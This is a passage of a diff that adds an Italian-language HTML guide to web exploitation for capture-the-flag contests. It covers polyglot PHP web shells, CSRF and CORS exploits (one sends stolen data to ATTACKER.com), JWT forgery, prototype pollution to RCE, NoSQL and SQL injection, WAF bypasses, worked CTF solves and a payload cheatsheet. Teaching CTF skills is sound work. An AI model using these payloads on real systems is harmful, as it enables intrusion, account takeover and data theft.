+<span class="cm"># Aggiungi magic bytes di immagine prima del PHP:</span>
+<span class="vuln">GIF89a&lt;?php system($_GET['c']); ?&gt;</span>
+<span class="cm"># Salvalo come shell.php o shell.gif.php</span>
+
+<span class="cm"># JPEG magic bytes + PHP:</span>
+<span class="prompt">$</span> printf '\xff\xd8\xff\xe0' > shell.php
+<span class="prompt">$</span> echo '&lt;?php system($_GET["c"]); ?&gt;' >> shell.php
+
+<span class="cm"># PNG con PHP:</span>
+<span class="prompt">$</span> printf '\x89PNG\r\n\x1a\n' > shell.php
+<span class="prompt">$</span> echo '&lt;?php system($_GET["c"]); ?&gt;' >> shell.php
+
+<span class="cm"># ===== .htaccess UPLOAD =====</span>
+<span class="cm"># Se puoi uploadare .htaccess:</span>
+<span class="vuln">AddType application/x-httpd-php .jpg</span>
+<span class="cm"># Ora qualsiasi .jpg nella directory viene eseguito come PHP!</span>
+
+<span class="cm"># ===== SVG XSS =====</span>
+<span class="vuln">&lt;svg xmlns="http://www.w3.org/2000/svg"&gt;
+  &lt;script&gt;alert(document.cookie)&lt;/script&gt;
+&lt;/svg&gt;</span></pre>
+    </div>
+</section>
+
+<!-- ==================== SEZIONE 12 ==================== -->
+<section id="s12" class="section">
+    <h2 class="section-title">🔗 12. CSRF, CORS & IDOR</h2>
+
+    <h3>CSRF (Cross-Site Request Forgery) <span class="severity sev-medium">MEDIUM</span></h3>
+    <div class="code-block">
+        <div class="code-header"><span class="lang">CSRF PoC</span><span class="badge badge-html">HTML</span></div>
+        <pre><span class="cm">&lt;!-- Forza il browser della vittima a fare una richiesta --&gt;</span>
+
+<span class="cm">&lt;!-- Auto-submit form (POST) --&gt;</span>
+<span class="vuln">&lt;form action="http://target.ctf/change-email" method="POST" id="csrf"&gt;
+  &lt;input name="email" value="hacker@evil.com"&gt;
+&lt;/form&gt;
+&lt;script&gt;document.getElementById('csrf').submit();&lt;/script&gt;</span>
+
+<span class="cm">&lt;!-- GET request con img --&gt;</span>
+<span class="vuln">&lt;img src="http://target.ctf/transfer?to=hacker&amount=1000"&gt;</span>
+
+<span class="cm">&lt;!-- JSON body CSRF (se Content-Type non è controllato) --&gt;</span>
+<span class="vuln">&lt;form action="http://target.ctf/api/change-role" method="POST"
+      enctype="text/plain"&gt;
+  &lt;input name='{"role":"admin","ignore":"' value='"}' &gt;
+&lt;/form&gt;</span></pre>
+    </div>
+
+    <h3>CORS Misconfiguration <span class="severity sev-medium">MEDIUM</span></h3>
+    <div class="code-block">
+        <div class="code-header"><span class="lang">Test CORS</span><span class="badge badge-curl">curl</span></div>
+        <pre><span class="cm"># Testa se riflette qualsiasi origin</span>
+<span class="prompt">$</span> curl -I -H "Origin: https://evil.com" http://target.ctf/api/user
+<span class="out">Access-Control-Allow-Origin: https://evil.com      ← VULNERABILE!
+Access-Control-Allow-Credentials: true              ← CRITICO!</span>
+
+<span class="cm"># Se riflette *, non può inviare credentials (meno grave)</span>
+<span class="cm"># Se riflette il tuo origin con credentials=true → puoi rubare dati</span>
+
+<span class="cm"># Exploit JS:</span>
+<span class="vuln">&lt;script&gt;
+  fetch('http://target.ctf/api/user', {credentials:'include'})
+    .then(r =&gt; r.text())
+    .then(d =&gt; fetch('https://ATTACKER.com/steal?d='+btoa(d)));
+&lt;/script&gt;</span></pre>
+    </div>
+
+    <h3>IDOR (Insecure Direct Object Reference) <span class="severity sev-high">HIGH</span></h3>
+    <div class="code-block">
+        <div class="code-header"><span class="lang">IDOR examples</span><span class="badge badge-http">HTTP</span></div>
+        <pre><span class="cm"># Cambia gli ID numerici</span>
+<span class="vuln">GET /api/invoice/1001</span>   <span class="cm">← tuo</span>
+<span class="vuln">GET /api/invoice/1000</span>   <span class="cm">← di un altro utente!</span>
+
+<span class="cm"># UUID? Prova a enumerare o cerca in log/JS/responses</span>
+<span class="vuln">GET /api/user/a1b2c3d4-e5f6-...</span>
+
+<span class="cm"># Cambia anche nei body POST</span>
+<span class="vuln">POST /api/delete-account
+{"user_id": 1}</span>   <span class="cm">← admin?</span>
+
+<span class="cm"># Parametri nell'URL</span>
+<span class="vuln">/download?file=report_1001.pdf</span>
+<span class="vuln">/download?file=report_1000.pdf</span>   <span class="cm"># altro utente</span>
+<span class="vuln">/download?file=../../../etc/passwd</span>  <span class="cm"># path traversal!</span></pre>
+    </div>
+</section>
+
+<!-- ==================== SEZIONE 13 ==================== -->
+<section id="s13" class="section">
+    <h2 class="section-title">🎫 13. JWT Attacks</h2>
+    <div class="vuln-header"><span class="severity sev-high">HIGH</span></div>
+
+    <div class="code-block">
+        <div class="code-header"><span class="lang">JWT Attacks</span><span class="badge badge-bash">Bash + Python</span></div>
+        <pre><span class="cm"># ===== STRUTTURA JWT =====</span>
+<span class="cm"># header.payload.signature (tutti base64url)</span>
+<span class="cm"># Decodifica su jwt.io o con:</span>
+<span class="prompt">$</span> echo "eyJhbGci..." | cut -d. -f2 | base64 -d 2>/dev/null
+<span class="out">{"sub":"user","role":"user","iat":1234567890}</span>
+
+<span class="cm"># ===== ATTACCO 1: alg:none =====</span>
+<span class="cm"># Cambia l'header in {"alg":"none","typ":"JWT"}</span>
+<span class="cm"># Cambia il payload: {"sub":"user","role":"admin"}</span>
+<span class="cm"># Rimuovi la firma (terzo segmento vuoto, ma lascia il punto)</span>
+<span class="vuln">eyJhbGciOiJub25lIiwidHlwIjoiSldUIn0.eyJzdWIiOiJ1c2VyIiwicm9sZSI6ImFkbWluIn0.</span>
+
+<span class="cm"># ===== ATTACCO 2: Brute-force secret (HS256) =====</span>
+<span class="prompt">$</span> hashcat -a 0 -m 16500 jwt.txt /usr/share/wordlists/rockyou.txt
+<span class="prompt">$</span> john jwt.txt --wordlist=rockyou.txt --format=HMAC-SHA256
+
+<span class="cm"># Con jwt_tool:</span>
+<span class="prompt">$</span> python3 jwt_tool.py JWT_TOKEN -C -d rockyou.txt
+
+<span class="cm"># Se il secret è debole (es. "secret", "password"), lo trovi subito</span>
+<span class="cm"># Poi forgi un nuovo token con il secret trovato</span>
+
+<span class="cm"># ===== ATTACCO 3: Key Confusion (RS256 → HS256) =====</span>
+<span class="cm"># Il server verifica con RSA public key</span>
+<span class="cm"># Cambi alg da RS256 a HS256</span>
+<span class="cm"># Firmi con la PUBLIC KEY come HMAC secret</span>
+<span class="cm"># Il server usa la public key per verifica HMAC → match!</span>
+
+<span class="prompt">$</span> python3 jwt_tool.py JWT_TOKEN -X k -pk public.pem
+
+<span class="cm"># ===== ATTACCO 4: JKU/JWK injection =====</span>
+<span class="cm"># Header: {"alg":"RS256","jku":"https://ATTACKER.com/jwks.json"}</span>
+<span class="cm"># Il server scarica le chiavi dal TUO server!</span>
+
+<span class="cm"># ===== ATTACCO 5: kid (Key ID) injection =====</span>
+<span class="cm"># Header: {"alg":"HS256","kid":"/dev/null"}</span>
+<span class="cm"># Se il server fa: key = file_get_contents(kid)</span>
+<span class="cm"># /dev/null è vuoto → secret="" → firma con stringa vuota</span>
+<span class="cm"># Oppure SQLi nel kid!</span>
+<span class="vuln">{"alg":"HS256","kid":"' UNION SELECT 'my-secret' -- "}</span></pre>
+    </div>
+
+    <div class="code-block">
+        <div class="code-header"><span class="lang">Python — Forge JWT</span><span class="badge badge-py">Python</span></div>
+        <pre><span class="kw">import</span> jwt
+
+<span class="cm"># Dopo aver trovato il secret "s3cret":</span>
+<span class="var">payload</span> = {
+    <span class="str">"sub"</span>: <span class="str">"admin"</span>,
+    <span class="str">"role"</span>: <span class="str">"admin"</span>,
+    <span class="str">"iat"</span>: <span class="num">1234567890</span>
+}
+<span class="var">token</span> = jwt.<span class="fn">encode</span>(<span class="var">payload</span>, <span class="str">"s3cret"</span>, algorithm=<span class="str">"HS256"</span>)
+<span class="fn">print</span>(<span class="var">token</span>)
+
+<span class="cm"># alg:none</span>
+<span class="kw">import</span> base64, json
+<span class="var">header</span> = base64.urlsafe_b64encode(json.<span class="fn">dumps</span>({<span class="str">"alg"</span>:<span class="str">"none"</span>,<span class="str">"typ"</span>:<span class="str">"JWT"</span>}).<span class="fn">encode</span>()).<span class="fn">rstrip</span>(<span class="str">b'='</span>)
+<span class="var">payload</span> = base64.urlsafe_b64encode(json.<span class="fn">dumps</span>({<span class="str">"sub"</span>:<span class="str">"admin"</span>,<span class="str">"role"</span>:<span class="str">"admin"</span>}).<span class="fn">encode</span>()).<span class="fn">rstrip</span>(<span class="str">b'='</span>)
+<span class="fn">print</span>(<span class="var">header</span>.<span class="fn">decode</span>() + <span class="str">"."</span> + <span class="var">payload</span>.<span class="fn">decode</span>() + <span class="str">"."</span>)</pre>
+    </div>
+</section>
+
+<!-- ==================== SEZIONE 14 ==================== -->
+<section id="s14" class="section">
+    <h2 class="section-title">⚗️ 14. Prototype Pollution & NoSQL Injection</h2>
+
+    <h3>Prototype Pollution (JavaScript) <span class="severity sev-high">HIGH</span></h3>
+    <div class="code-block">
+        <div class="code-header"><span class="lang">Prototype Pollution</span><span class="badge badge-js">JavaScript</span></div>
+        <pre><span class="cm">// Se il server fa deep merge/clone senza sanitizzazione:</span>
+<span class="cm">// merge(userInput, config)</span>
+
+<span class="cm">// Payload via JSON body:</span>
+<span class="vuln">{"__proto__": {"isAdmin": true}}</span>
+<span class="vuln">{"constructor": {"prototype": {"isAdmin": true}}}</span>
+
+<span class="cm">// Dopo, QUALSIASI oggetto che controlla .isAdmin lo troverà true!</span>
+<span class="cm">// if (user.isAdmin) → TRUE (ereditato dal prototipo)</span>
+
+<span class="cm">// Prototype Pollution → RCE (in Node.js con child_process):</span>
+<span class="vuln">{"__proto__": {"shell": "/proc/self/exe", "argv0": "console.log(require('child_process').execSync('cat /flag.txt').toString())//", "NODE_OPTIONS": "--require /proc/self/cmdline"}}</span>
+
+<span class="cm">// Oppure se il server usa ejs/pug per templating:</span>
+<span class="vuln">{"__proto__": {"outputFunctionName": "x;process.mainModule.require('child_process').execSync('cat /flag.txt');s"}}</span></pre>
+    </div>
+
+    <h3>NoSQL Injection (MongoDB) <span class="severity sev-high">HIGH</span></h3>
+    <div class="code-block">
+        <div class="code-header"><span class="lang">NoSQL Injection</span><span class="badge badge-js">MongoDB</span></div>
+        <pre><span class="cm"># Se il server fa: db.users.find({username: input, password: input})</span>
+<span class="cm"># E l'input è JSON parsato:</span>
+
+<span class="cm"># Auth bypass:</span>
+<span class="vuln">POST /login
+Content-Type: application/json
+
+{"username": {"$ne": ""}, "password": {"$ne": ""}}</span>
+<span class="cm"># $ne = not equal → trova qualsiasi utente con username e password non vuoti</span>
+
+<span class="cm"># Ottenere un utente specifico:</span>
+<span class="vuln">{"username": "admin", "password": {"$gt": ""}}</span>
+
+<span class="cm"># Regex:</span>
+<span class="vuln">{"username": "admin", "password": {"$regex": "^f"}}</span>
+<span class="cm"># Se ritorna OK → la password inizia con 'f'</span>
+<span class="cm"># Brute-force char per char come Blind SQLi!</span>
+
+<span class="cm"># URL-encoded (se il server prende query params):</span>
+<span class="vuln">username=admin&password[$ne]=x</span>
+<span class="vuln">username[$regex]=^admin&password[$gt]=</span>
+
+<span class="cm"># $where injection (JS execution!):</span>
+<span class="vuln">{"$where": "this.username == 'admin' && this.password.startsWith('f')"}</span></pre>
+    </div>
+</section>
+
+<!-- ==================== SEZIONE 15 ==================== -->
+<section id="s15" class="section">
+    <h2 class="section-title">⏱️ 15. Race Conditions & Logic Bugs</h2>
+
+    <h3>Race Conditions <span class="severity sev-medium">MEDIUM</span></h3>
+    <div class="code-block">
+        <div class="code-header"><span class="lang">Race Condition</span><span class="badge badge-py">Python</span></div>
+        <pre><span class="cm"># TOCTOU (Time of Check, Time of Use)</span>
+<span class="cm"># Esempio: coupon che può essere usato una sola volta</span>
+<span class="cm"># Ma se invii 100 richieste in parallelo, il check</span>
+<span class="cm"># "is coupon used?" avviene prima di "mark as used"</span>
+
+<span class="kw">import</span> requests
+<span class="kw">from</span> concurrent.futures <span class="kw">import</span> ThreadPoolExecutor
+
+<span class="var">url</span> = <span class="str">"http://target.ctf/apply-coupon"</span>
+<span class="var">cookies</span> = {<span class="str">"session"</span>: <span class="str">"YOUR_SESSION"</span>}
+<span class="var">data</span> = {<span class="str">"coupon"</span>: <span class="str">"FREEFLAG"</span>}
+
+<span class="kw">def</span> <span class="fn">send_request</span>(<span class="var">_</span>):
+    <span class="kw">return</span> requests.<span class="fn">post</span>(<span class="var">url</span>, data=<span class="var">data</span>, cookies=<span class="var">cookies</span>)
+
+<span class="cm"># Invia 50 richieste in parallelo</span>
+<span class="kw">with</span> ThreadPoolExecutor(max_workers=<span class="num">50</span>) <span class="kw">as</span> executor:
+    <span class="var">results</span> = <span class="fn">list</span>(executor.<span class="fn">map</span>(<span class="fn">send_request</span>, <span class="fn">range</span>(<span class="num">50</span>)))
+
+<span class="kw">for</span> r <span class="kw">in</span> <span class="var">results</span>:
+    <span class="kw">if</span> <span class="str">"success"</span> <span class="kw">in</span> r.text.lower():
+        <span class="fn">print</span>(<span class="str">"[+] Race won!"</span>, r.text[:100])</pre>
+    </div>
+
+    <h3>🧠 Logic Bugs comuni nelle CTF</h3>
+    <table>
+        <tr><th>Bug</th><th>Esempio</th><th>Exploit</th></tr>
+        <tr><td><strong>Negative quantity</strong></td><td>Shop: compra -1 item</td><td>Il prezzo diventa negativo → soldi gratis</td></tr>
+        <tr><td><strong>Integer overflow</strong></td><td>Quantity = 999999999</td><td>Il totale va in overflow → prezzo bassissimo</td></tr>
+        <tr><td><strong>Mass assignment</strong></td><td>API accetta campi extra</td><td>POST {"username":"x","role":"admin"}</td></tr>
+        <tr><td><strong>Password reset</strong></td><td>Token predicibile</td><td>Genera il token dello stesso timestamp</td></tr>
+        <tr><td><strong>2FA bypass</strong></td><td>Step 2 non verifica step 1</td><td>Vai diretto alla pagina post-2FA</td></tr>
+        <tr><td><strong>Forced browsing</strong></td><td>/admin non controlla auth</td><td>Accedi direttamente a /admin</td></tr>
+    </table>
+</section>
+
+<!-- ==================== SEZIONE 16 ==================== -->
+<section id="s16" class="section">
+    <h2 class="section-title">🛡️ 16. Edge Cases & WAF Bypass</h2>
+
+    <h3>🔥 WAF Bypass Techniques</h3>
+    <div class="code-block">
+        <div class="code-header"><span class="lang">WAF Bypass — Universale</span><span class="badge badge-http">HTTP</span></div>
+        <pre><span class="cm"># ===== ENCODING =====</span>
+<span class="vuln">URL encode:      %27%20OR%201%3D1--%20-</span>
+<span class="vuln">Double encode:   %2527%2520OR%25201%253D1</span>
+<span class="vuln">Unicode:         \u0027 OR 1=1</span>
+<span class="vuln">HTML entities:   &#39; OR 1=1</span>
+<span class="vuln">Hex:             0x27204f5220313d31</span>
+
+<span class="cm"># ===== CASE MIXING =====</span>
+<span class="vuln">SeLeCt, UnIoN, ScRiPt</span>
+
+<span class="cm"># ===== COMMENT INJECTION =====</span>
+<span class="vuln">UN/**/ION SEL/**/ECT</span>
+<span class="vuln">SEL%00ECT</span>                 <span class="cm"># null byte</span>
+
+<span class="cm"># ===== ALTERNATIVE SYNTAX =====</span>
+<span class="cm"># SQLi senza spazi:</span>
+<span class="vuln">'OR(1=1)#</span>
+<span class="vuln">'OR'1'='1</span>
+
+<span class="cm"># XSS senza &lt;script&gt;:</span>
+<span class="vuln">&lt;img src=x onerror=alert(1)&gt;</span>
+<span class="vuln">&lt;svg/onload=alert(1)&gt;</span>
+
+<span class="cm"># Command injection senza spazi:</span>
+<span class="vuln">{cat,/flag.txt}</span>
+<span class="vuln">cat$IFS/flag.txt</span>
+
+<span class="cm"># ===== HTTP PARAMETER POLLUTION =====</span>
+<span class="vuln">?id=1&id=2 UNION SELECT 1,2,3</span>
+<span class="cm"># Alcuni server prendono il primo, altri l'ultimo, il WAF potrebbe non controllare</span>
+
+<span class="cm"># ===== HTTP SMUGGLING (avanzato) =====</span>
+<span class="cm"># Discrepanza tra Content-Length e Transfer-Encoding</span>
+<span class="cm"># tra proxy/WAF e backend server</span>
+
+<span class="cm"># ===== CONTENT-TYPE SWITCH =====</span>
+<span class="cm"># Se il WAF controlla solo application/x-www-form-urlencoded</span>
+<span class="cm"># ma il backend accetta anche application/json</span>
+<span class="vuln">Content-Type: application/json
+{"username":"admin' OR 1=1-- -","password":"x"}</span>
+
+<span class="cm"># ===== CHUNKED TRANSFER =====</span>
+<span class="vuln">Transfer-Encoding: chunked
+
+5
+' OR
+4
+ 1=1
+3
+-- 
+0</span></pre>
+    </div>
+
+    <div class="card danger">
+        <div class="card-header">🚨 Edge Cases da ricordare nelle CTF</div>
+        <ul>
+            <li><strong>Tutti gli input sono vettori</strong> — headers, cookie, URL path, JSON body, XML, file upload filename, User-Agent, Referer</li>
+            <li><strong>HTTP methods</strong> — prova GET, POST, PUT, PATCH, DELETE, OPTIONS, HEAD</li>
+            <li><strong>Path normalization</strong> — <span class="il">/admin</span> bloccato? Prova <span class="il">/Admin</span>, <span class="il">/admin/</span>, <span class="il">/./admin</span>, <span class="il">//admin</span>, <span class="il">/admin..;/</span></li>
+            <li><strong>Backup files</strong> — <span class="il">.bak</span>, <span class="il">~</span>, <span class="il">.old</span>, <span class="il">.swp</span>, <span class="il">.sav</span>, <span class="il">Copy of</span></li>
+            <li><strong>Source maps</strong> — <span class="il">/app.js.map</span> espone il codice sorgente originale</li>
+            <li><strong>GraphQL introspection</strong> — <span class="il">{"query": "{__schema{types{name}}}"}</span></li>
+            <li><strong>WebSocket</strong> — intercetta con Burp, spesso meno protetto delle API HTTP</li>
+            <li><strong>Cache poisoning</strong> — manipola headers che vengono cachati (Host, X-Forwarded-Host)</li>
+        </ul>
+    </div>
+</section>
+
+<!-- ==================== SEZIONE 17 ==================== -->
+<section id="s17" class="section">
+    <h2 class="section-title">🏆 17. Esempi CTF Completi</h2>
+
+    <h3>Esempio A: Login bypass + SQLi dump <span class="diff-easy">Facile</span></h3>
+    <div class="example-scenario">
+        <h4>📋 Scenario: Pagina di login, nessun source code</h4>
+        <ol class="step-list">
+            <li><strong>Recon:</strong> <span class="il">curl -I</span> → Server: Apache, X-Powered-By: PHP</li>
+            <li><strong>Test login:</strong> username=<span class="il">admin' -- -</span>, password=<span class="il">x</span> → "Welcome admin!" → SQLi confermata</li>
+            <li><strong>Cerca la flag:</strong> c'è una pagina /admin ma dice "Only superadmin can see the flag"</li>
+            <li><strong>Union SQLi:</strong> Trova colonne con ORDER BY, poi estrai il database</li>
+        </ol>
+        <div class="code-block">
+            <div class="code-header"><span class="lang">Solve</span><span class="badge badge-bash">curl</span></div>
+            <pre><span class="cm"># Bypass login</span>
+<span class="prompt">$</span> curl -X POST http://target.ctf/login -d "username=admin' -- -&password=x" -v
+<span class="out">Set-Cookie: session=abc123</span>
+
+<span class="cm"># Cerca la flag: prova nell'area riservata</span>
+<span class="prompt">$</span> curl http://target.ctf/admin -b "session=abc123"
+<span class="out">"Only superadmin can see the flag"</span>
+
+<span class="cm"># Forse la flag è nel DB. Torniamo al login con Union SQLi:</span>
+<span class="prompt">$</span> curl -X POST http://target.ctf/login \
+  -d "username=' UNION SELECT 1,GROUP_CONCAT(table_name),3 FROM information_schema.tables WHERE table_schema=database()-- -&password=x"
+<span class="out">Welcome users,flags,sessions!</span>
+
+<span class="prompt">$</span> curl -X POST http://target.ctf/login \
+  -d "username=' UNION SELECT 1,GROUP_CONCAT(column_name),3 FROM information_schema.columns WHERE table_name='flags'-- -&password=x"
+<span class="out">Welcome id,value!</span>
+
+<span class="prompt">$</span> curl -X POST http://target.ctf/login \
+  -d "username=' UNION SELECT 1,GROUP_CONCAT(value),3 FROM flags-- -&password=x"
+<span class="out">Welcome flag{sql_1nj3ct10n_ez}!</span></pre>
+        </div>
+    </div>
+
+    <hr>
+
+    <h3>Esempio B: SSTI in Flask <span class="diff-medium">Medio</span></h3>
+    <div class="example-scenario">
+        <h4>📋 Scenario: App Flask con campo "name" che viene riflesso nella pagina</h4>
+        <div class="code-block">
+            <div class="code-header"><span class="lang">Solve</span><span class="badge badge-bash">curl</span></div>
+            <pre><span class="cm"># Test SSTI</span>
+<span class="prompt">$</span> curl "http://target.ctf/greet?name={{7*7}}"
+<span class="out">Hello 49!</span>    <span class="cm">← Jinja2 SSTI confermata!</span>
+
+<span class="cm"># Leggi config</span>
+<span class="prompt">$</span> curl "http://target.ctf/greet?name={{config}}"
+<span class="out">&lt;Config {'SECRET_KEY': 'not_the_flag', ...}&gt;</span>
+
+<span class="cm"># RCE</span>
+<span class="prompt">$</span> curl -G "http://target.ctf/greet" \
+  --data-urlencode "name={{lipsum.__globals__['os'].popen('cat /flag.txt').read()}}"
+<span class="out">Hello flag{sst1_t3mpl4t3_1nj3ct10n}!</span></pre>
+        </div>
+    </div>
+
+    <hr>
+
+    <h3>Esempio C: JWT alg:none + IDOR <span class="diff-medium">Medio</span></h3>
+    <div class="example-scenario">
+        <h4>📋 Scenario: API con JWT, devi accedere come admin</h4>
+        <div class="code-block">
+            <div class="code-header"><span class="lang">Solve</span><span class="badge badge-py">Python</span></div>
+            <pre><span class="kw">import</span> base64, json, requests
+
+<span class="cm"># Step 1: Login come utente normale, ottieni JWT</span>
+<span class="var">r</span> = requests.<span class="fn">post</span>(<span class="str">"http://target.ctf/api/login"</span>,
+    json={<span class="str">"username"</span>:<span class="str">"guest"</span>,<span class="str">"password"</span>:<span class="str">"guest"</span>})
+<span class="var">token</span> = <span class="var">r</span>.json()[<span class="str">"token"</span>]
+<span class="fn">print</span>(<span class="str">"Original:"</span>, <span class="var">token</span>)
+
+<span class="cm"># Step 2: Decodifica</span>
+<span class="var">parts</span> = <span class="var">token</span>.<span class="fn">split</span>(<span class="str">"."</span>)
+<span class="var">payload</span> = json.<span class="fn">loads</span>(base64.urlsafe_b64decode(<span class="var">parts</span>[<span class="num">1</span>] + <span class="str">"=="</span>))
+<span class="fn">print</span>(<span class="str">"Payload:"</span>, <span class="var">payload</span>)
+<span class="cm"># {"sub": "guest", "role": "user", "iat": ...}</span>
+
+<span class="cm"># Step 3: Forge con alg:none</span>
+<span class="var">new_header</span> = base64.urlsafe_b64encode(
+    json.<span class="fn">dumps</span>({<span class="str">"alg"</span>:<span class="str">"none"</span>,<span class="str">"typ"</span>:<span class="str">"JWT"</span>}).<span class="fn">encode</span>()
+).<span class="fn">rstrip</span>(<span class="str">b"="</span>)
+
+<span class="var">payload</span>[<span class="str">"role"</span>] = <span class="str">"admin"</span>
+<span class="var">payload</span>[<span class="str">"sub"</span>] = <span class="str">"admin"</span>
+<span class="var">new_payload</span> = base64.urlsafe_b64encode(
+    json.<span class="fn">dumps</span>(<span class="var">payload</span>).<span class="fn">encode</span>()
+).<span class="fn">rstrip</span>(<span class="str">b"="</span>)
+
+<span class="var">forged</span> = <span class="var">new_header</span>.<span class="fn">decode</span>() + <span class="str">"."</span> + <span class="var">new_payload</span>.<span class="fn">decode</span>() + <span class="str">"."</span>
+
+<span class="cm"># Step 4: Usa il token forgiato</span>
+<span class="var">r</span> = requests.<span class="fn">get</span>(<span class="str">"http://target.ctf/api/flag"</span>,
+    headers={<span class="str">"Authorization"</span>: <span class="str">f"Bearer {forged}"</span>})
+<span class="fn">print</span>(<span class="var">r</span>.text)
+<span class="cm"># {"flag": "flag{jwt_4lg_n0ne_ftw}"}</span></pre>
+        </div>
+    </div>
+
+    <hr>
+
+    <h3>Esempio D: LFI → Source code → Flag in config <span class="diff-medium">Medio</span></h3>
+    <div class="example-scenario">
+        <h4>📋 Scenario: App PHP con parametro <span class="il">?page=home</span></h4>
+        <div class="code-block">
+            <div class="code-header"><span class="lang">Solve</span><span class="badge badge-bash">curl</span></div>
+            <pre><span class="cm"># Test LFI</span>
+<span class="prompt">$</span> curl "http://target.ctf/?page=../../../../etc/passwd"
+<span class="out">root:x:0:0:root:/root:/bin/bash ...</span>    <span class="cm">← LFI confermata!</span>
+
+<span class="cm"># Leggi il source code con php://filter</span>
+<span class="prompt">$</span> curl "http://target.ctf/?page=php://filter/convert.base64-encode/resource=index"
+<span class="out">PD9waHAKaW5jbHVkZSgiY29uZmlnLnBocCIpOwo...</span>
+
+<span class="cm"># Decodifica</span>
+<span class="prompt">$</span> echo "PD9waHAK..." | base64 -d
+<span class="out">&lt;?php
+include("config.php");
+$page = $_GET['page'];
+include($page . ".php");   ← aggiunge .php!</span>
+
+<span class="cm"># Leggi config.php</span>
+<span class="prompt">$</span> curl "http://target.ctf/?page=php://filter/convert.base64-encode/resource=config"
+<span class="prompt">$</span> echo "..." | base64 -d
+<span class="out">&lt;?php
+$db_pass = "s3cret123";
+$flag = "flag{lf1_php_f1lt3r_ftw}";  ← BINGO!</span></pre>
+        </div>
+    </div>
+</section>
+
+<!-- ==================== SEZIONE 18 ==================== -->
+<section id="s18" class="section">
+    <h2 class="section-title">📋 18. Cheatsheet Mega-Rapido</h2>
+
+    <h3>💉 SQLi Quick Payloads</h3>
+    <div class="cheatsheet-grid">
+        <div class="cheat-item"><div class="cheat-cmd">' OR 1=1-- -</div><div class="cheat-desc">Auth bypass basico</div></div>
+        <div class="cheat-item"><div class="cheat-cmd">' UNION SELECT NULL,NULL,NULL-- -</div><div class="cheat-desc">Test numero colonne</div></div>
+        <div class="cheat-item"><div class="cheat-cmd">' UNION SELECT 1,version(),3-- -</div><div class="cheat-desc">Versione DB</div></div>
+        <div class="cheat-item"><div class="cheat-cmd">' AND SLEEP(5)-- -</div><div class="cheat-desc">Time-based blind</div></div>
+        <div class="cheat-item"><div class="cheat-cmd">GROUP_CONCAT(table_name) FROM information_schema.tables</div><div class="cheat-desc">Enumera tabelle (MySQL)</div></div>
+        <div class="cheat-item"><div class="cheat-cmd">name FROM sqlite_master WHERE type='table'</div><div class="cheat-desc">Enumera tabelle (SQLite)</div></div>
+    </div>
+
+    <h3>🪞 XSS Quick Payloads</h3>
+    <div class="cheatsheet-grid">
+        <div class="cheat-item"><div class="cheat-cmd">&lt;script&gt;alert(1)&lt;/script&gt;</div><div class="cheat-desc">Base XSS</div></div>
+        <div class="cheat-item"><div class="cheat-cmd">&lt;img src=x onerror=alert(1)&gt;</div><div class="cheat-desc">Senza tag script</div></div>
+        <div class="cheat-item"><div class="cheat-cmd">&lt;svg/onload=alert(1)&gt;</div><div class="cheat-desc">Shortest payload</div></div>
+        <div class="cheat-item"><div class="cheat-cmd">" onfocus=alert(1) autofocus x="</div><div class="cheat-desc">Escape da attributo</div></div>
+        <div class="cheat-item"><div class="cheat-cmd">javascript:alert(1)</div><div class="cheat-desc">In href/src</div></div>
+        <div class="cheat-item"><div class="cheat-cmd">&lt;img src=x onerror=eval(atob('YWxlcnQoMSk='))&gt;</div><div class="cheat-desc">Base64 bypass</div></div>
+    </div>
+
+    <h3>⌨️ Command Injection Quick</h3>
+    <div class="cheatsheet-grid">
+        <div class="cheat-item"><div class="cheat-cmd">; cat /flag.txt</div><div class="cheat-desc">Sequenziale</div></div>
+        <div class="cheat-item"><div class="cheat-cmd">| cat /flag.txt</div><div class="cheat-desc">Pipe</div></div>
+        <div class="cheat-item"><div class="cheat-cmd">$(cat /flag.txt)</div><div class="cheat-desc">Command substitution</div></div>
+        <div class="cheat-item"><div class="cheat-cmd">`cat /flag.txt`</div><div class="cheat-desc">Backtick</div></div>
+        <div class="cheat-item"><div class="cheat-cmd">;cat$IFS/flag.txt</div><div class="cheat-desc">No spaces ($IFS)</div></div>
+        <div class="cheat-item"><div class="cheat-cmd">;c'a't /flag.txt</div><div class="cheat-desc">Quote splitting bypass</div></div>
+    </div>
+
+    <h3>📁 LFI Quick Payloads</h3>
+    <div class="cheatsheet-grid">
+        <div class="cheat-item"><div class="cheat-cmd">../../../../etc/passwd</div><div class="cheat-desc">Classic path traversal</div></div>
+        <div class="cheat-item"><div class="cheat-cmd">php://filter/convert.base64-encode/resource=index</div><div class="cheat-desc">Leggi source PHP</div></div>
+        <div class="cheat-item"><div class="cheat-cmd">data://text/plain;base64,PD9waHAgc3lz...</div><div class="cheat-desc">LFI → RCE</div></div>
+        <div class="cheat-item"><div class="cheat-cmd">....//....//....//etc/passwd</div><div class="cheat-desc">Double dot bypass</div></div>
+        <div class="cheat-item"><div class="cheat-cmd">/proc/self/environ</div><div class="cheat-desc">Env vars + secrets</div></div>
+        <div class="cheat-item"><div class="cheat-cmd">/var/log/apache2/access.log</div><div class="cheat-desc">Log poisoning → RCE</div></div>
+    </div>
+
+    <h3>🧩 SSTI Quick Detection</h3>
+    <div class="cheatsheet-grid">
+        <div class="cheat-item"><div class="cheat-cmd">{{7*7}}</div><div class="cheat-desc">Jinja2/Twig → "49"</div></div>
+        <div class="cheat-item"><div class="cheat-cmd">${7*7}</div><div class="cheat-desc">Java EL/FreeMarker → "49"</div></div>
+        <div class="cheat-item"><div class="cheat-cmd">&lt;%= 7*7 %&gt;</div><div class="cheat-desc">ERB/EJS → "49"</div></div>
+        <div class="cheat-item"><div class="cheat-cmd">{{config}}</div><div class="cheat-desc">Flask config leak</div></div>
+        <div class="cheat-item"><div class="cheat-cmd">{{lipsum.__globals__['os'].popen('id').read()}}</div><div class="cheat-desc">Jinja2 RCE</div></div>
+        <div class="cheat-item"><div class="cheat-cmd">{{['id']|filter('system')}}</div><div class="cheat-desc">Twig 3 RCE</div></div>
+    </div>
+
+    <h3>🔧 curl Quick Reference</h3>
+    <div class="cheatsheet-grid">
+        <div class="cheat-item"><div class="cheat-cmd">curl -I URL</div><div class="cheat-desc">Solo headers</div></div>
+        <div class="cheat-item"><div class="cheat-cmd">curl -X POST -d "a=b" URL</div><div class="cheat-desc">POST form data</div></div>
+        <div class="cheat-item"><div class="cheat-cmd">curl -X POST -H "Content-Type: application/json" -d '{"k":"v"}' URL</div><div class="cheat-desc">POST JSON</div></div>
+        <div class="cheat-item"><div class="cheat-cmd">curl -b "session=abc" URL</div><div class="cheat-desc">Con cookie</div></div>
